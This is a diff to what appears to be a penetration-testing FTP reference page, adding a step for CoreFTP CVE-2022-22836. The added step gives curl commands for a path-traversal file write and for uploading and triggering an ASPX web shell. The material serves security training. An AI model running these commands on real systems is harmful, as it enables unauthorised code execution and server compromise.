@@ -243,7 +243,39 @@ put /tmp/test.txt
 
 > Every item above is a lab technique. None of them is a first step, and each needs its precondition verified first.
 
-## 10. Troubleshooting
+## 10. Known-vulnerability spot check: CoreFTP (CVE-2022-22836)
+
+### Step 13 — CoreFTP HTTPS PUT traversal
+
+<b>Priority:</b> Conditional · <b>Run on:</b> Kali · <b>Status:</b> Documented
+
+<b>Prerequisites:</b> Core FTP Server below build 727 with its HTTPS interface enabled and a working account — the flaw is in the HTTPS side, not the FTP protocol, and it is a path-traversal arbitrary file write.
+
+```bash
+curl -k -I https://<TARGET_IP>/
+curl -k -s -u <USERNAME>:<PASSWORD> https://<TARGET_IP>/ | head
+```
+
+```bash
+# proof of write: escape the sandbox before the path is normalised
+curl -k -X PUT -H "Host: <TARGET_IP>" --basic -u <USERNAME>:<PASSWORD> \
+  --data-binary "poc" --path-as-is "https://<TARGET_IP>/../../../../../../whoops"
+```
+
+```bash
+# place an ASPX shell in the IIS root, then trigger it
+curl -k -X PUT -H "Host: <TARGET_IP>" --basic -u <USERNAME>:<PASSWORD> \
+  --data-binary "@<FILE>" --path-as-is "https://<TARGET_IP>/../../../../../../inetpub/wwwroot/shell.aspx"
+curl -s "http://<TARGET_IP>/shell.aspx?cmd=whoami"
+```
+
+<b>Look for:</b> a <code>Server: Core FTP</code> banner below build 727, the traversal proof file landing outside the sandbox, and command output from the uploaded shell.
+<b>Decision:</b> build below 727 and the PUT succeeds → confirm the file on the target, then drop a shell (<a href="#/p/shell-payloads">payloads page</a>). Build 727 or later, or the PUT is rejected → not vulnerable; stop and stay with the version checks in Steps 10-12.
+<b>Next:</b> Payloads &amp; Web Shells for the shell, then file-transfer and cleanup.
+<b>Common mistake:</b> letting the client normalise <code>../</code>. Plain <code>curl</code> without <code>--path-as-is</code> (and every browser) collapses the traversal before it leaves the box.
+<b>Evidence:</b> the version/build banner, the exact PUT request, the created file path, and the <code>whoami</code> output.
+
+## 11. Troubleshooting
 
 | Symptom | Cause | Fix |
 | --- | --- | --- |
@@ -257,7 +289,7 @@ put /tmp/test.txt
 
 <b>Stop condition:</b> anonymous denied, no credentials, and no writable or web-served directory → FTP is a dead end. Move to the next service.
 
-## 11. Quick workflow
+## 12. Quick workflow
 
 1. <code>nmap -sCV -p21</code> — version.
 2. <code>nmap --script ftp-anon,ftp-syst,ftp-vsftpd-backdoor -p21</code> — anonymous check.
@@ -268,26 +300,28 @@ put /tmp/test.txt
 7. Write test — only if authorised and the directory looks web-served.
 8. Record the banner, the anonymous result, and every file path you used.
 
-## 12. Evidence to preserve
+## 13. Evidence to preserve
 
 - The <code>220</code> banner and the <code>230</code> anonymous response.
 - The recursive directory listing.
 - Every downloaded file, kept in <code><OUTPUT_DIR></code> with its original name.
 - The exact <code>get</code>/<code>wget</code> command for anything you quote in the report.
 
-## 13. Related pages
+## 14. Related pages
 
 - [Nmap — Complete Command Reference](https://app.notion.com/p/4011e51238b581669e09d615530aa92a) — port discovery and script selection
 - [HTTP & HTTPS — Complete Command Reference](https://app.notion.com/p/4011e51238b581649211c0c5db9c94f8) — if FTP shares a web root
 - [SSH — Complete Command Reference](https://app.notion.com/p/4011e51238b58123b446cc627bc02913) — SFTP is SSH, not FTP
 - [📖 OSCP Command Handbook](https://app.notion.com/p/4011e51238b581689fafe0600844e4a7) — placeholders and statuses
 
-## 14. References
+## 15. References
 
 - <code>ftp(1)</code> — <code>-p</code> is passive mode: [https://man7.org/linux/man-pages/man1/ftp.1.html](https://man7.org/linux/man-pages/man1/ftp.1.html)
 - NSE <code>ftp-anon</code>: [https://nmap.org/nsedoc/scripts/ftp-anon.html](https://nmap.org/nsedoc/scripts/ftp-anon.html)
 - vsftpd security notes: [https://security.appspot.com/vsftpd.html](https://security.appspot.com/vsftpd.html)
 
-## 15. Verification note
+## 16. Verification note
 
 Flags were checked against the local <code>ftp</code>, <code>wget</code> and <code>nmap</code> help output. No FTP session was opened against a live host for this page; everything is <b>Syntax Checked</b> or <b>Documented</b>. The <code>ftp -p</code> clarification (passive mode, not port) is a correction of a common misreading, not a lab result.
+
+Step 13 was adapted from the private lotus-vault field notes and checked against the local <code>curl</code> help output. CVE-2022-22836 is environment specific: it needs Core FTP Server below build 727 with the HTTPS service enabled, and no such server was available here, so the step is <b>Documented</b>. The <code>--path-as-is</code> flag is the whole point — without it the client normalises the traversal.
